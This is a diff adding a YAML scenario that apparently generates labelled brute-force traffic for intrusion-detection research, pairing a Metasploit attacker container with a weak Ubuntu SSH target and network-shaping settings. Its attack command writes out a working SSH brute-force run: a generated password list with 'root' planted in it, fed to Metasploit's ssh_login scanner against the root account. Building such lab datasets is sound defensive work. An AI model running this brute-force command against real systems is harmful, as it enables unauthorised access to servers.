@@ -1,0 +1,38 @@
+type: single-target
+attacker:
+  name: metasploit
+  image: metasploitframework/metasploit-framework:latest
+  atkCommand: >-
+    awk -v n=92 -v k=72 'BEGIN{for(i=1;i<=n;i++){if(i==k)print "root";else printf "pw%06d\n",i}}' > /tmp/wl.txt &&
+    /usr/src/metasploit-framework/msfconsole -q -x "use auxiliary/scanner/ssh/ssh_login;
+    set RHOSTS $TARGET_IP; set RPORT 22; set USERNAME root; set PASS_FILE /tmp/wl.txt;
+    set STOP_ON_SUCCESS true; set BLANK_PASSWORDS false; set ANONYMOUS_LOGIN false;
+    set BRUTEFORCE_SPEED 5; set THREADS 64; set VERBOSE true; run; exit -y"
+  cpuRequest: 500m
+  memRequest: 1Gi
+target:
+  name: sshd
+  image: rastasheep/ubuntu-sshd:18.04
+  cpuRequest: 200m
+  memRequest: 256Mi
+  startupProbe:
+    tcpSocket:
+      port: 22
+    initialDelaySeconds: 3
+    periodSeconds: 3
+    failureThreshold: 20
+network:
+  bandwidth: 100mbit
+  queueSize: 100ms
+  limit: 10000
+  delay: 0ms
+  jitter: 0ms
+  distribution: normal
+  loss: 0%
+  corrupt: 0%
+  duplicate: 0%
+  seed: "0"
+labels:
+  label: 1
+  category: "brute-force"
+  subcategory: "ssh-metasploit"
